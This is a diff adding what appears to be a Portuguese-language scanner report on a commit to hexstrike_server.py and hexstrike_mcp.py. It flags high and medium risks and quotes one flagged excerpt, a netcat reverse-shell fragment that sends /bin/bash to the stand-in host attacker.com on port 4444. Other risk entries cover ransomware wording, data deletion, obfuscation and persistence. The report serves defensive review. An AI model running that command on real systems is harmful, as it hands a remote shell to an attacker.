@@ -1,0 +1,84 @@
+[
+ {
+  "commit": "d689933ff579d839c676c82b231f8e98326c5f04",
+  "data": "2026-12-24",
+  "veredito": "VERMELHO",
+  "atalaia": "fb2a9a4",
+  "filtro": 4,
+  "trechos": [
+   [
+    "Abre acesso remoto ao computador (shell reverso)",
+    "hexstrike_server.py",
+    14596,
+    "\"| nc -e /bin/bash attacker.com 4444\","
+   ]
+  ],
+  "riscos": [
+   [
+    "alto",
+    "Abre acesso remoto ao computador (shell reverso)",
+    "hexstrike_server.py"
+   ],
+   [
+    "alto",
+    "Fala em sequestrar arquivos e cobrar resgate",
+    "hexstrike_mcp.py"
+   ],
+   [
+    "medio",
+    "Apaga arquivo ou pasta",
+    "hexstrike_server.py"
+   ],
+   [
+    "medio",
+    "Cita arquivo de usuários do sistema",
+    "hexstrike_server.py"
+   ],
+   [
+    "medio",
+    "Comando envia dado pela rede",
+    "hexstrike_server.py"
+   ],
+   [
+    "medio",
+    "Código embaralhado",
+    "hexstrike_server.py"
+   ],
+   [
+    "medio",
+    "Código envia dado pela rede",
+    "hexstrike_mcp.py"
+   ],
+   [
+    "medio",
+    "Executa comando ou código no computador",
+    "hexstrike_server.py"
+   ],
+   [
+    "medio",
+    "Fala em extrair dado escondido (confira o contexto)",
+    "hexstrike_mcp.py"
+   ],
+   [
+    "medio",
+    "Instala algo que continua rodando depois (poder sensível)",
+    "hexstrike_mcp.py"
+   ],
+   [
+    "medio",
+    "Instrução escondida em comentário",
+    "hexstrike_server.py"
+   ],
+   [
+    "medio",
+    "Pede poder de administrador",
+    "hexstrike_server.py"
+   ],
+   [
+    "medio",
+    "Permissão ampla ou proteção desligada (poder sensível)",
+    "hexstrike_server.py"
+   ]
+  ]
+ }
+]
